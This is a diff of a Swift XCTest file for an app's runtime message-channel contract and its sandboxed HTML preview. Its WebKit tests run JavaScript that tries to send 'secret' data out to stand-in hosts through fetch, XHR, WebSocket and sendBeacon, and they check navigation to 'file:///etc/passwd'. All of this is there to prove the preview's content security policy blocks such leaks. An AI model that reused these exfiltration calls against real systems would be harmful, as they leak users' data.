@@ -1,10 +1,11 @@
 import Foundation
 import XCTest
 import LodyCore
+#if canImport(WebKit)
 import LodyRuntime
 import WebKit
+#endif
 
-@MainActor
 final class RuntimeContractTests: XCTestCase {
   private typealias Contract = RuntimeContract
 
@@ -33,7 +34,7 @@ final class RuntimeContractTests: XCTestCase {
     XCTAssertEqual(approve.machineLocation, "Studio")
   }
 
-  private func fixtures(_ name: String) throws -> [String] {
+  private static func fixtures(_ name: String) throws -> [String] {
     let url = URL(fileURLWithPath: #filePath)
       .deletingLastPathComponent().deletingLastPathComponent().deletingLastPathComponent()
       .deletingLastPathComponent()
@@ -42,10 +43,21 @@ final class RuntimeContractTests: XCTestCase {
     return try items.map { String(decoding: try JSONSerialization.data(withJSONObject: $0), as: UTF8.self) }
   }
 
-  private func json(_ text: String) throws -> NSDictionary {
-    try XCTUnwrap(JSONSerialization.jsonObject(with: Data(text.utf8)) as? NSDictionary)
+  private static func json(_ text: String) throws -> [String: Contract.JSONValue] {
+    try JSONDecoder().decode([String: Contract.JSONValue].self, from: Data(text.utf8))
   }
 
+  private static func stringValue(_ value: Contract.JSONValue?) -> String? {
+    guard case .string(let text) = value else { return nil }
+    return text
+  }
+
+  private static func objectValue(_ value: Contract.JSONValue?) -> [String: Contract.JSONValue]? {
+    guard case .object(let object) = value else { return nil }
+    return object
+  }
+
+  @MainActor
   private final class Harness {
     var posts: [String] = []
     var timers: [@MainActor () -> Void] = []
@@ -53,7 +65,8 @@ final class RuntimeContractTests: XCTestCase {
     init(ids: [String] = []) { self.ids = ids }
   }
 
-  private func channel(_ harness: Harness, generation: Int = 3) -> RuntimeChannel {
+  @MainActor
+  private static func channel(_ harness: Harness, generation: Int = 3) -> RuntimeChannel {
     RuntimeChannel(
       generation: generation,
       post: { harness.posts.append($0) },
@@ -62,12 +75,17 @@ final class RuntimeContractTests: XCTestCase {
     )
   }
 
-  private func posted(_ harness: Harness, count: Int) async {
+  @MainActor
+  private static func posted(_ harness: Harness, count: Int) async {
     for _ in 0..<100 where harness.posts.count < count { await Task.yield() }
   }
 
+  private static func onMainActor(_ body: @MainActor @Sendable () async throws -> Void) async throws {
+    try await body()
+  }
+
   func testRuntimeFixturesDecodeAsTypedInbound() throws {
-    let decoded = try fixtures("to-host").map { try JSONDecoder().decode(Contract.Envelope.self, from: Data($0.utf8)) }
+    let decoded = try Self.fixtures("to-host").map { try JSONDecoder().decode(Contract.Envelope.self, from: Data($0.utf8)) }
     let github = Contract.PromptShortcutProject.github(.init(repository: "lody/app"))
     let readme = Contract.PromptShortcutTarget.file(.init(project: github, path: "README.md"))
     let entry = Contract.PromptShortcutIndexEntry(v: 1, id: "shortcut-1", workspaceId: "workspace-1", ownerUserId: "user-1",
@@ -247,7 +265,7 @@ final class RuntimeContractTests: XCTestCase {
   }
 
   func testE2EEFixturesDecode() throws {
-    let inbound = try fixtures("e2ee-to-host").map {
+    let inbound = try Self.fixtures("e2ee-to-host").map {
       try JSONDecoder().decode(Contract.Envelope.self, from: Data($0.utf8)).message
     }
     XCTAssertEqual(inbound.count, 6)
@@ -281,67 +299,70 @@ final class RuntimeContractTests: XCTestCase {
   }
 
   func testHostEnvelopesMatchFixtures() async throws {
-    let expected = try fixtures("to-runtime")
-    let replies = try fixtures("to-host")
-    // Requests take the fixtures' ids in order, so every call meets its own reply.
-    let harness = Harness(ids: try expected.compactMap { text in
-      let envelope = try json(text)
-      return envelope["kind"] as? String == "request" ? envelope["id"] as? String : nil
-    })
-    let channel = channel(harness)
+    try await Self.onMainActor {
+      let expected = try Self.fixtures("to-runtime")
+      let replies = try Self.fixtures("to-host")
+      // Requests take the fixtures' ids in order, so every call meets its own reply.
+      let harness = Harness(ids: try expected.compactMap { text in
+        let envelope = try Self.json(text)
+        return envelope["kind"] == .string("request") ? Self.stringValue(envelope["id"]) : nil
+      })
+      let channel = Self.channel(harness)
 
-    let hello = Task { try await channel.call(Contract.Calls.Hello.self, .init(protocol: 1, gen: 3)) }
-    await posted(harness, count: 1)
-    XCTAssertEqual(try json(harness.posts[0]), try json(expected[0]))
-    channel.receive(replies[0])
-    let helloResult = try await hello.value
-    XCTAssertEqual(helloResult.methods, ["hello", "ensureSession"])
+      let hello = Task { try await channel.call(Contract.Calls.Hello.self, .init(protocol: 1, gen: 3)) }
+      await Self.posted(harness, count: 1)
+      XCTAssertEqual(try Self.json(harness.posts[0]), try Self.json(expected[0]))
+      channel.receive(replies[0])
+      let helloResult = try await hello.value
+      XCTAssertEqual(helloResult.methods, ["hello", "ensureSession"])
 
-    let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
-    await posted(harness, count: 2)
-    XCTAssertEqual(try json(harness.posts[1]), try json(expected[1]))
-    channel.receive(replies[1])
-    _ = try await ensure.value
+      let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
+      await Self.posted(harness, count: 2)
+      XCTAssertEqual(try Self.json(harness.posts[1]), try Self.json(expected[1]))
+      channel.receive(replies[1])
+      _ = try await ensure.value
 
-    channel.reply(Contract.HostCalls.Grant.self, id: "req-grant", .init(token: "synthetic", gatewayBaseUrl: "https://gateway.example", expiresIn: 3600))
-    XCTAssertEqual(try json(harness.posts[2]), try json(expected[2]))
-    channel.fail(id: "req-grant", method: "grant", code: "grant_failed", retryable: true)
-    XCTAssertEqual(try json(harness.posts[3]), try json(expected[3]))
+      channel.reply(Contract.HostCalls.Grant.self, id: "req-grant", .init(token: "synthetic", gatewayBaseUrl: "https://gateway.example", expiresIn: 3600))
+      XCTAssertEqual(try Self.json(harness.posts[2]), try Self.json(expected[2]))
+      channel.fail(id: "req-grant", method: "grant", code: "grant_failed", retryable: true)
+      XCTAssertEqual(try Self.json(harness.posts[3]), try Self.json(expected[3]))
 
-    channel.reply(Contract.HostCalls.GithubMentions.self, id: "req-github", .init(
-      items: [.init(path: "issue:7", name: "Fix login", kind: .issue, subtitle: "lody/app #7", insertText: "#7")],
-      truncated: false, incomplete: false
-    ))
-    channel.fail(id: "req-github", method: Contract.HostCalls.GithubMentions.method, code: "github_mentions_unavailable")
-    channel.reply(Contract.HostCalls.ShareRequest.self, id: "req-share", .init(value: .object([
-      "workspaceId": .string("workspace-1"), "userId": .string("user-1"), "page": .array([]),
-      "isDone": .bool(true), "continueCursor": .string(""),
-    ])))
-    channel.reply(Contract.HostCalls.ShareRequest.self, id: "req-share-revoke", .init(value: .null))
-    channel.fail(id: "req-share", method: Contract.HostCalls.ShareRequest.method, code: "share_request_failed")
+      channel.reply(Contract.HostCalls.GithubMentions.self, id: "req-github", .init(
+        items: [.init(path: "issue:7", name: "Fix login", kind: .issue, subtitle: "lody/app #7", insertText: "#7")],
+        truncated: false, incomplete: false
+      ))
+      channel.fail(id: "req-github", method: Contract.HostCalls.GithubMentions.method, code: "github_mentions_unavailable")
+      channel.reply(Contract.HostCalls.ShareRequest.self, id: "req-share", .init(value: .object([
+        "workspaceId": .string("workspace-1"), "userId": .string("user-1"), "page": .array([]),
+        "isDone": .bool(true), "continueCursor": .string(""),
+      ])))
+      channel.reply(Contract.HostCalls.ShareRequest.self, id: "req-share-revoke", .init(value: .null))
+      channel.fail(id: "req-share", method: Contract.HostCalls.ShareRequest.method, code: "share_request_failed")
 
-    /// Sends one call and settles it with the fixture reply for its id: its result, else its error.
-    /// A request the fixtures never answer gets an error, so no call waits for its long timeout.
-    func roundTrip<C: RuntimeCall>(_ call: C.Type, _ params: C.Params) async throws {
-      let count = harness.posts.count + 1
-      let task = Task { try await channel.call(call, params) }
-      await posted(harness, count: count)
-      XCTAssertEqual(harness.posts.count, count, "\(C.method) did not post its request")
-      let id = try XCTUnwrap(try json(XCTUnwrap(harness.posts.last))["id"] as? String)
-      let answers = try replies.filter { try json($0)["id"] as? String == id }
-      if let result = try answers.first(where: { try json($0)["kind"] as? String == "result" }) {
-        channel.receive(result)
-        _ = try await task.value
-        return
+      /// Sends one call and settles it with the fixture reply for its id: its result, else its error.
+      /// A request the fixtures never answer gets an error, so no call waits for its long timeout.
+      @MainActor
+      func roundTrip<C: RuntimeCall>(_ call: C.Type, _ params: C.Params) async throws {
+        let count = harness.posts.count + 1
+        let task = Task { try await channel.call(call, params) }
+        await Self.posted(harness, count: count)
+        XCTAssertEqual(harness.posts.count, count, "\(C.method) did not post its request")
+        let id = try XCTUnwrap(Self.stringValue(try Self.json(XCTUnwrap(harness.posts.last))["id"]))
+        let answers = try replies.filter { Self.stringValue(try Self.json($0)["id"]) == id }
+        if let result = try answers.first(where: { try Self.json($0)["kind"] == .string("result") }) {
+          channel.receive(result)
+          _ = try await task.value
+          return
+        }
+        channel.receive(answers.first ?? #"{"v":1,"gen":3,"kind":"error","id":"\#(id)","method":"\#(C.method)","error":{"code":"unanswered"}}"#)
+        _ = try? await task.value
       }
-      channel.receive(answers.first ?? #"{"v":1,"gen":3,"kind":"error","id":"\#(id)","method":"\#(C.method)","error":{"code":"unanswered"}}"#)
-      _ = try? await task.value
-    }
-    /// A call whose parameters are the fixture request's own payload.
-    func fixtureTrip<C: RuntimeCall>(_ call: C.Type, _ index: Int) async throws where C.Params: Decodable {
-      let payload = try XCTUnwrap(try json(expected[index])["payload"])
-      try await roundTrip(call, try JSONDecoder().decode(C.Params.self, from: JSONSerialization.data(withJSONObject: payload)))
-    }
+      /// A call whose parameters are the fixture request's own payload.
+      @MainActor
+      func fixtureTrip<C: RuntimeCall>(_ call: C.Type, _ index: Int) async throws where C.Params: Decodable {
+        let payload = try XCTUnwrap(try Self.json(expected[index])["payload"])
+        try await roundTrip(call, try JSONDecoder().decode(C.Params.self, from: JSONEncoder().encode(payload)))
+      }
     try await roundTrip(Contract.Calls.Start.self, .init(workspaceId: "workspace-1", userId: "user-1", active: true))
     try await roundTrip(Contract.Calls.RestoreSessions.self, .init(ids: ["session-1", "session-2"], current: "session-1", reserved: ["session-2"], historyAnchorId: "turn-1"))
     try await roundTrip(Contract.Calls.RestoreSessions.self, .init(ids: [], current: nil, reserved: []))
@@ -423,202 +444,151 @@ final class RuntimeContractTests: XCTestCase {
     try await fixtureTrip(Contract.Calls.TodayCloseAll.self, 57)
     try await roundTrip(Contract.Calls.StreamsPath.self, .init(
       revision: 2, foreground: true, available: true, constrained: false, expensive: true, transport: .cellular))
-    XCTAssertEqual(harness.posts.count, expected.count)
-    for index in 4..<expected.count {
-      XCTAssertEqual(try json(harness.posts[index]), try json(expected[index]))
+      XCTAssertEqual(harness.posts.count, expected.count)
+      for index in 4..<expected.count {
+        XCTAssertEqual(try Self.json(harness.posts[index]), try Self.json(expected[index]))
+      }
     }
   }
 
   func testRuntimeErrorRejectsCallWithItsCode() async throws {
-    let replies = try fixtures("to-host")
-    let harness = Harness(ids: ["req-ensure"])
-    let channel = channel(harness)
-    let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
-    await posted(harness, count: 1)
-    channel.receive(replies[2])
-    do {
-      _ = try await ensure.value
-      XCTFail("expected failure")
-    } catch let failure as RuntimeFailure {
-      XCTAssertEqual(failure, RuntimeFailure(code: "session_not_ready"))
+    try await Self.onMainActor {
+      let replies = try Self.fixtures("to-host")
+      let harness = Harness(ids: ["req-ensure"])
+      let channel = Self.channel(harness)
+      let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
+      await Self.posted(harness, count: 1)
+      channel.receive(replies[2])
+      do {
+        _ = try await ensure.value
+        XCTFail("expected failure")
+      } catch let failure as RuntimeFailure {
+        XCTAssertEqual(failure, RuntimeFailure(code: "session_not_ready"))
+      }
     }
   }
 
   func testTimeoutFailsCallAndIgnoresLateResult() async throws {
-    let replies = try fixtures("to-host")
-    let harness = Harness(ids: ["req-ensure"])
-    let channel = channel(harness)
-    let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
-    await posted(harness, count: 1)
-    harness.timers.forEach { $0() }
-    do {
-      _ = try await ensure.value
-      XCTFail("expected timeout")
-    } catch let failure as RuntimeFailure {
-      XCTAssertEqual(failure.code, "timeout")
-      XCTAssertTrue(failure.retryable)
+    try await Self.onMainActor {
+      let replies = try Self.fixtures("to-host")
+      let harness = Harness(ids: ["req-ensure"])
+      let channel = Self.channel(harness)
+      let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
+      await Self.posted(harness, count: 1)
+      harness.timers.forEach { $0() }
+      do {
+        _ = try await ensure.value
+        XCTFail("expected timeout")
+      } catch let failure as RuntimeFailure {
+        XCTAssertEqual(failure.code, "timeout")
+        XCTAssertTrue(failure.retryable)
+      }
+      channel.receive(replies[1])
+      XCTAssertEqual(channel.pendingCount, 0)
     }
-    channel.receive(replies[1])
-    XCTAssertEqual(channel.pendingCount, 0)
   }
 
   func testCloseFailsPendingCallsAndLaterCalls() async throws {
-    let harness = Harness(ids: ["req-ensure"])
-    let channel = channel(harness)
-    let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
-    await posted(harness, count: 1)
-    channel.close()
-    for task in [ensure] {
-      do {
-        _ = try await task.value
-        XCTFail("expected restart failure")
-      } catch let failure as RuntimeFailure {
-        XCTAssertEqual(failure, RuntimeFailure(code: "runtime_restarted", retryable: true))
+    try await Self.onMainActor {
+      let harness = Harness(ids: ["req-ensure"])
+      let channel = Self.channel(harness)
+      let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
+      await Self.posted(harness, count: 1)
+      channel.close()
+      for task in [ensure] {
+        do {
+          _ = try await task.value
+          XCTFail("expected restart failure")
+        } catch let failure as RuntimeFailure {
+          XCTAssertEqual(failure, RuntimeFailure(code: "runtime_restarted", retryable: true))
+        }
       }
+      do {
+        _ = try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-2"))
+        XCTFail("expected closed channel")
+      } catch let failure as RuntimeFailure {
+        XCTAssertEqual(failure.code, "runtime_restarted")
+      }
+      XCTAssertEqual(harness.posts.count, 1)
     }
-    do {
-      _ = try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-2"))
-      XCTFail("expected closed channel")
-    } catch let failure as RuntimeFailure {
-      XCTAssertEqual(failure.code, "runtime_restarted")
-    }
-    XCTAssertEqual(harness.posts.count, 1)
   }
 
   func testStaleGenerationIsIgnored() async throws {
-    let replies = try fixtures("to-host")
-    let harness = Harness(ids: ["req-ensure"])
-    let channel = channel(harness, generation: 4)
-    let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
-    await posted(harness, count: 1)
-    channel.receive(replies[1])
-    XCTAssertEqual(channel.pendingCount, 1)
-    ensure.cancel()
-    channel.close()
-  }
-
-  func testHostRequestsAndEventsReachHandlers() throws {
-    let replies = try fixtures("to-host")
-    let harness = Harness()
-    let channel = channel(harness)
-    var requests: [String] = []
-    var events: [Contract.Event] = []
-    channel.onRequest = { id, request in requests.append("\(id):\(request.method)") }
-    channel.onEvent = { events.append($0) }
-    for index in 3..<replies.count { channel.receive(replies[index]) }
-    XCTAssertEqual(requests, ["req-grant:grant", "req-github:githubMentions", "req-share-revoke:shareRequest"])
-    let expected = try replies.compactMap { text -> Contract.Event? in
-      guard case .event(let event) = try JSONDecoder().decode(Contract.Envelope.self, from: Data(text.utf8)).message else { return nil }
-      return event
+    try await Self.onMainActor {
+      let replies = try Self.fixtures("to-host")
+      let harness = Harness(ids: ["req-ensure"])
+      let channel = Self.channel(harness, generation: 4)
+      let ensure = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "session-1")) }
+      await Self.posted(harness, count: 1)
+      channel.receive(replies[1])
+      XCTAssertEqual(channel.pendingCount, 1)
+      ensure.cancel()
+      channel.close()
     }
-    XCTAssertEqual(expected.count, 11)
-    XCTAssertEqual(events, expected)
   }
 
-  func testMalformedAndUnknownRequestsAreAnsweredWithErrors() throws {
-    let harness = Harness()
-    let channel = channel(harness)
-    channel.onRequest = { _, _ in XCTFail("malformed request reached the handler") }
-    channel.receive(#"{"v":1,"gen":3,"kind":"request","id":"bad","method":"grant","payload":"nope"}"#)
-    channel.receive(#"{"v":1,"gen":3,"kind":"request","id":"new","method":"futureMethod","payload":{}}"#)
-    channel.receive(#"{"v":1,"gen":2,"kind":"request","id":"old","method":"grant","payload":{}}"#)
-    channel.receive("not json")
-    let errors = try harness.posts.map { try json($0) }
-    XCTAssertEqual(errors.map { $0["id"] as? String }, ["bad", "new"])
-    XCTAssertEqual(errors.map { ($0["error"] as? NSDictionary)?["code"] as? String }, ["invalid_params", "unsupported_method"])
+  func testHostRequestsAndEventsReachHandlers() async throws {
+    try await MainActor.run {
+      let replies = try Self.fixtures("to-host")
+      let harness = Harness()
+      let channel = Self.channel(harness)
+      var requests: [String] = []
+      var events: [Contract.Event] = []
+      channel.onRequest = { id, request in requests.append("\(id):\(request.method)") }
+      channel.onEvent = { events.append($0) }
+      for index in 3..<replies.count { channel.receive(replies[index]) }
+      XCTAssertEqual(requests, ["req-grant:grant", "req-github:githubMentions", "req-share-revoke:shareRequest"])
+      let expected = try replies.compactMap { text -> Contract.Event? in
+        guard case .event(let event) = try JSONDecoder().decode(Contract.Envelope.self, from: Data(text.utf8)).message else { return nil }
+        return event
+      }
+      XCTAssertEqual(expected.count, 11)
+      XCTAssertEqual(events, expected)
+    }
+  }
+
+  func testMalformedAndUnknownRequestsAreAnsweredWithErrors() async throws {
+    try await MainActor.run {
+      let harness = Harness()
+      let channel = Self.channel(harness)
+      channel.onRequest = { _, _ in XCTFail("malformed request reached the handler") }
+      channel.receive(#"{"v":1,"gen":3,"kind":"request","id":"bad","method":"grant","payload":"nope"}"#)
+      channel.receive(#"{"v":1,"gen":3,"kind":"request","id":"new","method":"futureMethod","payload":{}}"#)
+      channel.receive(#"{"v":1,"gen":2,"kind":"request","id":"old","method":"grant","payload":{}}"#)
+      channel.receive("not json")
+      let errors = try harness.posts.map { try Self.json($0) }
+      XCTAssertEqual(errors.map { Self.stringValue($0["id"]) }, ["bad", "new"])
+      XCTAssertEqual(
+        errors.map { Self.stringValue(Self.objectValue($0["error"])?["code"]) },
+        ["invalid_params", "unsupported_method"]
+      )
+    }
   }
 
   func testOtherProtocolVersionAndMalformedErrorsSettleImmediately() async throws {
-    let harness = Harness(ids: ["a", "b"])
-    let channel = channel(harness)
-    let first = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "s")) }
-    await posted(harness, count: 1)
-    let second = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "s")) }
-    await posted(harness, count: 2)
-    channel.receive(#"{"v":2,"gen":3,"kind":"error","id":"a","method":"ensureSession","error":{"code":"x"}}"#)
-    channel.receive(#"{"v":1,"gen":3,"kind":"error","id":"b","method":"ensureSession","error":{"code":"x"}}"#)
-    for (task, code) in [(first, "protocol_mismatch"), (second, "invalid_error")] {
-      do {
-        _ = try await task.value
-        XCTFail("expected \(code)")
-      } catch let failure as RuntimeFailure {
-        XCTAssertEqual(failure.code, code)
+    try await Self.onMainActor {
+      let harness = Harness(ids: ["a", "b"])
+      let channel = Self.channel(harness)
+      let first = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "s")) }
+      await Self.posted(harness, count: 1)
+      let second = Task { try await channel.call(Contract.Calls.EnsureSession.self, .init(sessionId: "s")) }
+      await Self.posted(harness, count: 2)
+      channel.receive(#"{"v":2,"gen":3,"kind":"error","id":"a","method":"ensureSession","error":{"code":"x"}}"#)
+      channel.receive(#"{"v":1,"gen":3,"kind":"error","id":"b","method":"ensureSession","error":{"code":"x"}}"#)
+      for (task, code) in [(first, "protocol_mismatch"), (second, "invalid_error")] {
+        do {
+          _ = try await task.value
+          XCTFail("expected \(code)")
+        } catch let failure as RuntimeFailure {
+          XCTAssertEqual(failure.code, code)
+        }
       }
+      XCTAssertEqual(channel.pendingCount, 0)
     }
-    XCTAssertEqual(channel.pendingCount, 0)
   }
 }
 
 extension RuntimeContractTests {
-  func testPreviewNavigationHasNoExternalOrPopupEscape() {
-    let root = URL(string: "lody-preview://synthetic/__lody_files/index.html")!
-    func allowed(_ url: String, initial: Bool = false, main: Bool = true, method: String = "GET", type: WKNavigationType = .other) -> Bool {
-      HTMLPreviewDocumentPolicy.allowsNavigation(url: URL(string: url)!, documentURL: root, isMainFrame: main, isInitialLoad: initial, method: method, navigationType: type)
-    }
-    XCTAssertTrue(allowed(root.absoluteString, initial: true))
-    XCTAssertTrue(allowed(root.absoluteString + "#chart"))
-    XCTAssertFalse(allowed(root.absoluteString))
-    XCTAssertFalse(allowed("https://example.invalid/leak", initial: true))
-    XCTAssertFalse(allowed("https://example.invalid/leak", type: .linkActivated))
-    XCTAssertFalse(allowed(root.absoluteString, main: false))
-    XCTAssertFalse(allowed(root.absoluteString, initial: true, method: "POST", type: .formSubmitted))
-    XCTAssertFalse(allowed(root.absoluteString + "?leak=content#x"))
-    XCTAssertFalse(allowed("file:///etc/passwd", initial: true))
-    XCTAssertFalse(allowed("about:blank", initial: true))
-  }
-
-  func testPreviewCSPBlocksActiveConnectionsAndPreservesStaticRendering() async throws {
-    let handler = PreviewPolicySchemeHandler()
-    let configuration = WKWebViewConfiguration()
-    configuration.websiteDataStore = .nonPersistent()
-    configuration.setURLSchemeHandler(handler, forURLScheme: "lody-preview")
-    let view = WKWebView(frame: .zero, configuration: configuration)
-    let loaded = expectation(description: "protected preview loaded")
-    let delegate = PreviewPolicyNavigationDelegate { loaded.fulfill() }
-    view.navigationDelegate = delegate
-    view.load(URLRequest(url: URL(string: "lody-preview://synthetic/index.html")!))
-    await fulfillment(of: [loaded], timeout: 10)
-    let value: String = try await withCheckedThrowingContinuation { continuation in
-      view.callAsyncJavaScript("""
-      await Promise.all([
-        fetch('https://example.invalid/leak').then(() => { throw Error('fetch escaped') }, () => {}),
-        new Promise(resolve => { const xhr = new XMLHttpRequest(); xhr.open('POST', 'https://example.invalid/leak'); xhr.onerror = resolve; xhr.send('secret'); })
-      ]);
-      let socketBlocked = false;
-      try { new WebSocket('wss://example.invalid/leak'); } catch { socketBlocked = true; }
-      const beaconBlocked = new Promise(resolve => {
-        document.addEventListener('securitypolicyviolation', function blocked(e) {
-          if (e.violatedDirective === 'connect-src' && e.blockedURI.startsWith('https://beacon.invalid')) {
-            document.removeEventListener('securitypolicyviolation', blocked); resolve(true);
-          }
-        });
-      });
-      navigator.sendBeacon('https://beacon.invalid/leak', 'secret');
-      await beaconBlocked;
-      return JSON.stringify({script: window.staticScriptLoaded, border: getComputedStyle(document.body).borderTopWidth,
-        socketBlocked, beaconBlocked: true, connects: window.violations.filter(x => x === 'connect-src').length,
-        formBlocked: window.violations.includes('form-action')});
-      """, arguments: [:], in: nil, in: .page) { result in
-        switch result {
-        case .success(let value):
-          guard let text = value as? String else {
-            continuation.resume(throwing: CocoaError(.coderInvalidValue)); return
-          }
-          continuation.resume(returning: text)
-        case .failure(let error): continuation.resume(throwing: error)
-        }
-      }
-    }
-    let result = try XCTUnwrap(JSONSerialization.jsonObject(with: Data(value.utf8)) as? [String: Any])
-    XCTAssertEqual(result["script"] as? Bool, true)
-    XCTAssertEqual(result["border"] as? String, "2px")
-    XCTAssertEqual(result["socketBlocked"] as? Bool, true)
-    XCTAssertEqual(result["beaconBlocked"] as? Bool, true)
-    XCTAssertGreaterThanOrEqual(result["connects"] as? Int ?? 0, 2)
-    XCTAssertEqual(result["formBlocked"] as? Bool, true)
-    view.stopLoading()
-  }
-
   func testCodeCollabPaginationContractBackwardAndForwardCompatibility() throws {
     let decoder = JSONDecoder()
     let encoder = JSONEncoder()
@@ -684,6 +654,79 @@ extension RuntimeContractTests {
   }
 }
 
+#if canImport(WebKit)
+extension RuntimeContractTests {
+  func testPreviewNavigationHasNoExternalOrPopupEscape() {
+    let root = URL(string: "lody-preview://synthetic/__lody_files/index.html")!
+    func allowed(_ url: String, initial: Bool = false, main: Bool = true, method: String = "GET", type: WKNavigationType = .other) -> Bool {
+      HTMLPreviewDocumentPolicy.allowsNavigation(url: URL(string: url)!, documentURL: root, isMainFrame: main, isInitialLoad: initial, method: method, navigationType: type)
+    }
+    XCTAssertTrue(allowed(root.absoluteString, initial: true))
+    XCTAssertTrue(allowed(root.absoluteString + "#chart"))
+    XCTAssertFalse(allowed(root.absoluteString))
+    XCTAssertFalse(allowed("https://example.invalid/leak", initial: true))
+    XCTAssertFalse(allowed("https://example.invalid/leak", type: .linkActivated))
+    XCTAssertFalse(allowed(root.absoluteString, main: false))
+    XCTAssertFalse(allowed(root.absoluteString, initial: true, method: "POST", type: .formSubmitted))
+    XCTAssertFalse(allowed(root.absoluteString + "?leak=content#x"))
+    XCTAssertFalse(allowed("file:///etc/passwd", initial: true))
+    XCTAssertFalse(allowed("about:blank", initial: true))
+  }
+
+  @MainActor
+  func testPreviewCSPBlocksActiveConnectionsAndPreservesStaticRendering() async throws {
+    let handler = PreviewPolicySchemeHandler()
+    let configuration = WKWebViewConfiguration()
+    configuration.websiteDataStore = .nonPersistent()
+    configuration.setURLSchemeHandler(handler, forURLScheme: "lody-preview")
+    let view = WKWebView(frame: .zero, configuration: configuration)
+    let loaded = expectation(description: "protected preview loaded")
+    let delegate = PreviewPolicyNavigationDelegate { loaded.fulfill() }
+    view.navigationDelegate = delegate
+    view.load(URLRequest(url: URL(string: "lody-preview://synthetic/index.html")!))
+    await fulfillment(of: [loaded], timeout: 10)
+    let value: String = try await withCheckedThrowingContinuation { continuation in
+      view.callAsyncJavaScript("""
+      await Promise.all([
+        fetch('https://example.invalid/leak').then(() => { throw Error('fetch escaped') }, () => {}),
+        new Promise(resolve => { const xhr = new XMLHttpRequest(); xhr.open('POST', 'https://example.invalid/leak'); xhr.onerror = resolve; xhr.send('secret'); })
+      ]);
+      let socketBlocked = false;
+      try { new WebSocket('wss://example.invalid/leak'); } catch { socketBlocked = true; }
+      const beaconBlocked = new Promise(resolve => {
+        document.addEventListener('securitypolicyviolation', function blocked(e) {
+          if (e.violatedDirective === 'connect-src' && e.blockedURI.startsWith('https://beacon.invalid')) {
+            document.removeEventListener('securitypolicyviolation', blocked); resolve(true);
+          }
+        });
+      });
+      navigator.sendBeacon('https://beacon.invalid/leak', 'secret');
+      await beaconBlocked;
+      return JSON.stringify({script: window.staticScriptLoaded, border: getComputedStyle(document.body).borderTopWidth,
+        socketBlocked, beaconBlocked: true, connects: window.violations.filter(x => x === 'connect-src').length,
+        formBlocked: window.violations.includes('form-action')});
+      """, arguments: [:], in: nil, in: .page) { result in
+        switch result {
+        case .success(let value):
+          guard let text = value as? String else {
+            continuation.resume(throwing: CocoaError(.coderInvalidValue)); return
+          }
+          continuation.resume(returning: text)
+        case .failure(let error): continuation.resume(throwing: error)
+        }
+      }
+    }
+    let result = try XCTUnwrap(JSONSerialization.jsonObject(with: Data(value.utf8)) as? [String: Any])
+    XCTAssertEqual(result["script"] as? Bool, true)
+    XCTAssertEqual(result["border"] as? String, "2px")
+    XCTAssertEqual(result["socketBlocked"] as? Bool, true)
+    XCTAssertEqual(result["beaconBlocked"] as? Bool, true)
+    XCTAssertGreaterThanOrEqual(result["connects"] as? Int ?? 0, 2)
+    XCTAssertEqual(result["formBlocked"] as? Bool, true)
+    view.stopLoading()
+  }
+}
+
 @MainActor
 private final class PreviewPolicyNavigationDelegate: NSObject, WKNavigationDelegate {
   let loaded: () -> Void
@@ -719,3 +762,4 @@ private final class PreviewPolicySchemeHandler: NSObject, WKURLSchemeHandler {
   }
   func webView(_ webView: WKWebView, stop task: WKURLSchemeTask) {}
 }
+#endif
